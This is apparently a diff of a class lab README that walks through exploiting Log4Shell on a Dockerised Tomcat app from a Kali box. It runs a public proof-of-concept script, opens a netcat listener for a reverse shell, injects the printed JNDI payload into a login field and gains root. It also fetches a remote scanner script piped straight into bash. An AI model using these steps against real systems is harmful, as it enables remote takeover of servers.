@@ -24,27 +24,36 @@ rm requirements.txt
 
 Install docker
 ```
-sudo apt install docker.io
+apt update
+apt install docker.io
 ```
 
 Build the docker file
 ```
-sudo docker build -t log4j-shell-poc
+docker build -t log4j-shell-poc
 ```
 
 Run the file
 ```
-sudo docker run --network host log4j-shell-poc
+docker run --network host log4j-shell-poc
 ```
 
+![docker_run](https://user-images.githubusercontent.com/59936853/155433146-720bde87-a43c-4ce8-97f3-ff6bf7b9bb09.PNG)
+
+The vulnerable web application is now up and running, making the Ubuntu machine exploitable.
+
 ### Attacker Setup
+For this attack we are going to use a python script to setup a python server. This server will act a an LDAP server. The script will also generate the a command we will be injecting into the vulnerable web application to exploit log4j. We will be executing remote commands from a netcat session. 
+
+Open a new terminal on the Kali box. 
+
 Clone the GitHub repository to the Kali Box in the user home folder:
 ```
 git clone https://github.com/kozmer/log4j-shell-poc
 cd log4j-shell-poc
 ```
 
-You will need to download the Java SE Development kit 8u20 from: https://www.oracle.com/java/technologies/javase/javase8-archive-downloads.html#license-lightbox. An oracle account is needed but it's free.
+You will need to download the Java SE Development kit 8u20 from: https://www.oracle.com/java/technologies/javase/javase8-archive-downloads.html#license-lightbox. An oracle account is needed but this is free. The purpose of this install is so that the python script can generate the command needed to exploit the Ubuntu server.
 
 Place the downloaded file into the log4j-shell-poc directory and unpack it
 ```
@@ -62,45 +71,50 @@ Install the requirements
 pip install -r requirements.txt
 ```
 
-All we need from this directory at this point is the poc.py and jdk file, so feel free to clean up a little.
+The final step is to switch out the poc.py file for an updated version. This exploitation was created with the intention of the Attacker and Vulnerable Server being on the same machine. I found [this modified version](https://github.com/kozmer/log4j-shell-poc/blob/99e7790c3ef7c8f106d7fb9a5a798688a942b36b/poc.py) of the poc.py file which has additional options for more versatility.
 
-Before we run the exploit, lets update the verbiage to be more clear!
-I found [this modified version](https://github.com/kozmer/log4j-shell-poc/blob/99e7790c3ef7c8f106d7fb9a5a798688a942b36b/poc.py) of the poc.py file which has extra options for more versatility.
+### Exploiting the Vulnerable Host
 
 Start the exploit:
 ```
-sudo python3 poc.py --serversip 192.168.101 --webport 8000 --ncip 192.168.1.101 --ncport 9001
+sudo python3 poc.py --serversip 192.168.1.101 --webport 8000 --ncip 192.168.1.101 --ncport 9001
 ```
-* Note: "serversip" here referes to a python server that the exploit sets up on the Kali Box. This is not the IP of the tomcat server.
+* Note: "serversip" here refers to a python server that is setup on the Kali Box. This is not the IP of the tomcat server.
 
-Start a netcat session from a new terminal 
+![image](https://user-images.githubusercontent.com/59936853/155434425-089305df-4f6b-4a1c-a32a-e8a515634779.png)
+
+
+Start a netcat session from a new terminal:
 ```
 nc -nvlp 9001
 ```
+![image](https://user-images.githubusercontent.com/59936853/155434548-ff65fe65-dc35-4473-858f-9aaf11be951a.png)
 
-Open the webserver in a the browser
+
+Open the web server in a the browser
 ```
 http://192.168.1.100:8080/
 ```
+![image](https://user-images.githubusercontent.com/59936853/155434587-822e1357-36e4-4ccf-b3a2-d21f76ca4be1.png)
 
 You may have noticed that after running the poc.py file, starting the python server, an injection command was printed. This is what we will use to exploit the box!
 
 ![The_Payload](https://user-images.githubusercontent.com/59936853/155239908-ab6a5a5e-e7ba-4291-b3f3-02c747473bc9.PNG)
 
-Copy this command and put in the username box on the webapp:
+Copy this command and put in the username box on the web app:
 
 ![Username](https://user-images.githubusercontent.com/59936853/155239979-393a8b2f-d5db-458c-bed9-63a541fa3ef1.PNG)
 
-Then hit the login button and watch the magic unfold:
+Then hit the login button and watch as the injection is detected on the Python Server and the Netcat listener intercepts the connection:
 
 ![Explit_Working](https://user-images.githubusercontent.com/59936853/155240021-ef3db612-b00d-4540-97f6-748519a1e5b9.PNG)
 
-In the netcat session you will have root privileges and the power to commit some tomfoolery.
+The netcat session will have root privileges, run a `whoami` and `id` to verify. I also ran an `ls` to show that the connection is made to the tomcat server (/usr/local/tomact) directly. 
 
 ### Scanning for the Vulnerability
 
 In a new terminal, open a new ssh connection the Tomcat server.
-Then download the log4j scanner:
+Then download the dependencies for the log4j scanner then run the scanner:
 ```
 sudo -i
 apt install unzip locate
@@ -108,11 +122,17 @@ updatedb
 wget https://raw.githubusercontent.com/rubo77/log4j_checker_beta/main/log4j_checker_beta.sh -q -O - | bash 
 ```
 
-This scanner will print out all vulnerable log4j files and where to find them so that they can be updated!
+This scanner will print out all vulnerable log4j files and where to find them so that they can be updated.
 
 ![starting_the_scanner](https://user-images.githubusercontent.com/59936853/155242079-15966b55-8ab2-466d-9320-8bb754236b69.PNG)
-![vulns_detected](https://user-images.githubusercontent.com/59936853/155242090-6021d2d1-4e90-4b85-90c5-0e81aca5a131.PNG)
-![6_vulns](https://user-images.githubusercontent.com/59936853/155242098-7e6e1700-d846-458b-934b-cc4e595769da.PNG)
+![image](https://user-images.githubusercontent.com/59936853/155435513-b2550e21-ee50-48ad-86f5-4db0bc9c7d5c.png)
+![image](https://user-images.githubusercontent.com/59936853/155435535-24a29388-8a52-4112-849e-a45cbd57a043.png)
+
+
+Notice here that java is not installed. This is because Java was never directly installed onto the Ubuntu host because a docker container was used to setup the web application. Were the Tomcat server to be built manually and configured for log4j, then Java would be installed. 
+
+### Fixing the Vulnerabilities
+
 
 
 # Class Demo Exploitation
